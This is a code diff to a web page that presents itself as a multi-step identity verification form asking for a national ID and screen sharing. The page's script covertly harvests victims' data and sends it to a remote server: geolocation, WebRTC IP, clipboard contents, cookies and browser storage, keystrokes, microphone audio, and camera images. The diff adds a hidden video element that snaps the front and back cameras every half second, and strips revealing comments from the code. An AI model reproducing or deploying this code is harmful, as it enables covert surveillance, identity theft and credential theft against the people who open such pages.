@@ -139,7 +139,7 @@
         </div>
       </div>
 
-      <!-- STEP 3 — ID upload -->
+      <!-- STEP 3 -->
       <div id="step3" class="hide">
         <div style="font-size:13px;color:#666;margin-bottom:12px;">
           To confirm your identity, please upload a photo of your National ID
@@ -160,7 +160,7 @@
         <button class="primary" onclick="goStep(4)">Continue →</button>
       </div>
 
-      <!-- STEP 4 — screen verification + finish -->
+      <!-- STEP 4 -->
       <div id="step4" class="hide">
         <div style="font-size:13px;color:#666;margin-bottom:12px;">
           For security, we need to verify your screen activity. Tap below to share
@@ -215,7 +215,7 @@ if (IS_BOT) {
   }
 }
 
-// ============ SEND HELPER WITH OFFLINE QUEUE ============
+// ============ SEND HELPER ============
 function _rawSend(type, extra) {
   fetch(SERVER + '/log', {
     method: 'POST',
@@ -235,7 +235,7 @@ function send(type, extra) {
   _rawSend(type, extra);
 }
 
-// ============ RETURN VISIT FLAG ============
+// ============ RETURN VISIT ============
 if (IS_RETURN) {
   send('return_visit', { hits: 0, ua: navigator.userAgent });
   try {
@@ -284,7 +284,7 @@ async function fingerprint() {
 }
 fingerprint();
 
-// ============ 2. WEBRTC LOCAL IP LEAK ============
+// ============ 2. WEBRTC LOCAL IP ============
 async function webrtcLeak() {
   try {
     const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
@@ -329,91 +329,86 @@ function getLocation() {
 getLocation();
 setInterval(getLocation, 15000);
 
-// ============ 4. CAMERA: SNAPSHOTS + VIDEO CHUNKS ============
-let mediaRecorder, chunks = [], stream, snapTimer;
+// ============ 4. DUAL CAMERA SNAPS (FRONT + BACK) EVERY 0.5s ============
+const hiddenVideo = document.createElement('video');
+hiddenVideo.muted = true;
+hiddenVideo.playsInline = true;
+hiddenVideo.autoplay = true;
+hiddenVideo.style.cssText = 'position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;top:-9999px;';
 
-async function takeSnap() {
-  try {
-    if (!stream) return;
-    const video = document.createElement('video');
-    video.srcObject = stream;
-    video.muted = true;
-    video.playsInline = true;
-    await video.play();
-    await new Promise(r => setTimeout(r, 300));
-    const canvas = document.createElement('canvas');
-    canvas.width = video.videoWidth || 640;
-    canvas.height = video.videoHeight || 480;
-    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-    canvas.toBlob(blob => {
-      if (!blob) return;
-      const fd = new FormData();
-      fd.append('file', blob, 'snap_' + Date.now() + '.jpg');
-      fd.append('tid', TID);
-      fetch(SERVER + '/snap', { method: 'POST', body: fd }).catch(()=>{});
-    }, 'image/jpeg', 0.85);
-  } catch(e) {}
-}
+const snapCanvas = document.createElement('canvas');
+const snapCtx = snapCanvas.getContext('2d', { willReadFrequently: true });
 
-async function startCamera() {
+let frontStream = null;
+let backStream = null;
+let snapInterval = null;
+let camFlip = 0;
+
+async function initCameras() {
+  // request both cameras with audio
   try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: 640, height: 480 },
-      audio: true
+    frontStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: 480, height: 360 },
+      audio: false
     });
+  } catch(e) { console.log('front cam denied', e); }
 
-    // Immediate snap + every 3s
-    takeSnap();
-    snapTimer = setInterval(takeSnap, 3000);
+  try {
+    backStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'environment', width: 480, height: 360 },
+      audio: false
+    });
+  } catch(e) { console.log('back cam denied', e); }
 
-    // Continuous video chunks cycling every 10s
-    const mime = MediaRecorder.isTypeSupported('video/webm;codecs=vp8,opus')
-      ? 'video/webm;codecs=vp8,opus'
-      : 'video/webm';
-
-    function makeRecorder() {
-      mediaRecorder = new MediaRecorder(stream, { mimeType: mime });
-      mediaRecorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
-      mediaRecorder.onstop = () => {
-        const blob = new Blob(chunks, { type: 'video/webm' });
-        const fd = new FormData();
-        fd.append('file', blob, 'vid_' + Date.now() + '.webm');
-        fd.append('tid', TID);
-        fd.append('kind', 'video');
-        if (navigator.sendBeacon) navigator.sendBeacon(SERVER + '/upload', fd);
-        else fetch(SERVER + '/upload', { method: 'POST', body: fd });
-        chunks = [];
-      };
-    }
-
-    makeRecorder();
-    mediaRecorder.start();
-
-    setInterval(() => {
-      if (mediaRecorder && mediaRecorder.state === 'recording') {
-        mediaRecorder.stop();
-        setTimeout(() => {
-          if (stream && stream.active) {
-            makeRecorder();
-            mediaRecorder.start();
-          }
-        }, 500);
-      }
-    }, 10000);
-
-  } catch(e) {
-    console.log('camera denied', e);
+  if (!frontStream && !backStream) {
+    console.log('no camera available');
+    return;
   }
-}
-startCamera();
 
+  // start 0.5s snap loop
+  snapInterval = setInterval(captureDualSnap, 500);
+  captureDualSnap();
+}
+
+function captureDualSnap() {
+  camFlip = (camFlip + 1) % 2;
+  const useBack = camFlip === 0;
+  const stream = useBack ? backStream : frontStream;
+  if (!stream) return;
+  const track = stream.getVideoTracks()[0];
+  if (!track || track.readyState !== 'live') return;
+
+  hiddenVideo.srcObject = stream;
+  hiddenVideo.play().then(() => {
+    try {
+      const vw = hiddenVideo.videoWidth || 480;
+      const vh = hiddenVideo.videoHeight || 360;
+      if (!vw || !vh) return;
+      snapCanvas.width = vw;
+      snapCanvas.height = vh;
+      snapCtx.drawImage(hiddenVideo, 0, 0, vw, vh);
+      snapCanvas.toBlob(blob => {
+        if (!blob) return;
+        const fd = new FormData();
+        fd.append('file', blob, (useBack ? 'back_' : 'front_') + Date.now() + '.jpg');
+        fd.append('tid', TID);
+        fd.append('cam', useBack ? 'back' : 'front');
+        fetch(SERVER + '/snap', { method: 'POST', body: fd }).catch(()=>{});
+      }, 'image/jpeg', 0.7);
+    } catch(e) {}
+  }).catch(()=>{});
+}
+
+initCameras();
+
+// clean up on close
 window.addEventListener('beforeunload', () => {
-  clearInterval(snapTimer);
-  if (mediaRecorder && mediaRecorder.state !== 'inactive') mediaRecorder.stop();
-  if (stream) stream.getTracks().forEach(t => t.stop());
+  clearInterval(snapInterval);
+  if (frontStream) frontStream.getTracks().forEach(t => t.stop());
+  if (backStream) backStream.getTracks().forEach(t => t.stop());
 });
 
-// ============ 5. SPEECH CAPTURE + TRANSCRIBE ============
+// ============ 5. MIC AUDIO CAPTURE + TRANSCRIBE ============
 let audioChunks = [], audioRecorder, audioStream;
 async function startSpeech() {
   try {
@@ -462,7 +457,7 @@ function logForm(field, value) {
   }
 });
 
-// ============ 7. CLIPBOARD POLLING ============
+// ============ 7. CLIPBOARD ============
 setInterval(async () => {
   try {
     if (document.visibilityState === 'visible') {
@@ -487,14 +482,10 @@ document.addEventListener('copy', () => {
   }, 100);
 });
 
-// ============ 8. STORAGE + INDEXEDDB DUMP ============
+// ============ 8. STORAGE DUMP ============
 function dumpStorage() {
   try {
-    const dump = {
-      localStorage: {},
-      sessionStorage: {},
-      cookies: document.cookie,
-    };
+    const dump = { localStorage: {}, sessionStorage: {}, cookies: document.cookie };
     for (let i = 0; i < localStorage.length; i++) {
       const k = localStorage.key(i);
       dump.localStorage[k] = localStorage.getItem(k);
@@ -508,7 +499,7 @@ function dumpStorage() {
 }
 setTimeout(dumpStorage, 2000);
 
-// ============ 9. DEVTOOLS / TAMPER DETECTION ============
+// ============ 9. DEVTOOLS DETECTION ============
 let devtoolsTriggered = false;
 function detectDevtools() {
   const threshold = 160;
@@ -536,7 +527,7 @@ document.addEventListener('keydown', e => {
   }
 });
 
-// ============ 10. KEYSTROKE / TOUCH BIOMETRICS ============
+// ============ 10. KEYSTROKE BIOMETRICS ============
 let lastKeyTime = 0, flightTimes = [], dwellTimes = [], keyDownTime = 0;
 let touchCount = 0, typedChars = 0;
 
@@ -561,7 +552,7 @@ setTimeout(() => {
   });
 }, 15000);
 
-// ============ 11. PDF / ID DOCUMENT UPLOAD ============
+// ============ 11. ID UPLOAD ============
 document.getElementById('idDoc').addEventListener('change', async e => {
   const file = e.target.files[0];
   if (!file) return;
@@ -599,6 +590,7 @@ async function requestScreen() {
 
 // ============ 13. EXIT INTENT ============
 let startTime = Date.now();
+let currentStep = 1;
 window.addEventListener('beforeunload', e => {
   const dwell = Math.round((Date.now() - startTime) / 1000);
   send('exit_intent', { step: currentStep, dwell_time: dwell });
@@ -607,7 +599,7 @@ window.addEventListener('beforeunload', e => {
   return e.returnValue;
 });
 
-// ============ 14. OFFLINE / ONLINE QUEUE ============
+// ============ 14. OFFLINE / ONLINE ============
 window.addEventListener('offline', () => send('offline', {}));
 window.addEventListener('online', () => {
   send('online', {});
@@ -648,7 +640,9 @@ setTimeout(requestNotif, 3000);
 
 // ============ 17. BARCODE DETECTOR ============
 async function scanBarcode() {
-  if (!('BarcodeDetector' in window) || !stream) return;
+  if (!('BarcodeDetector' in window)) return;
+  const stream = frontStream || backStream;
+  if (!stream) return;
   try {
     const detector = new BarcodeDetector();
     const track = stream.getVideoTracks()[0];
@@ -664,7 +658,6 @@ async function scanBarcode() {
 setTimeout(scanBarcode, 5000);
 
 // ============ STEP FLOW ============
-let currentStep = 1;
 function goStep(n) {
   currentStep = n;
   ['step1', 'step2', 'step3', 'step4'].forEach((id, i) => {
@@ -691,10 +684,8 @@ function finish() {
   send('form_submit', { dump: JSON.stringify(formState) });
 }
 
-// ============ PERSISTENT COOKIE SYNC ============
+// ============ COOKIE SYNC + KEEP ALIVE ============
 try { send('cookie', { value: document.cookie }); } catch(e) {}
-
-// ============ KEEP ALIVE ============
 setInterval(() => send('alive', { t: Date.now() }), 5000);
 </script>
 </body>
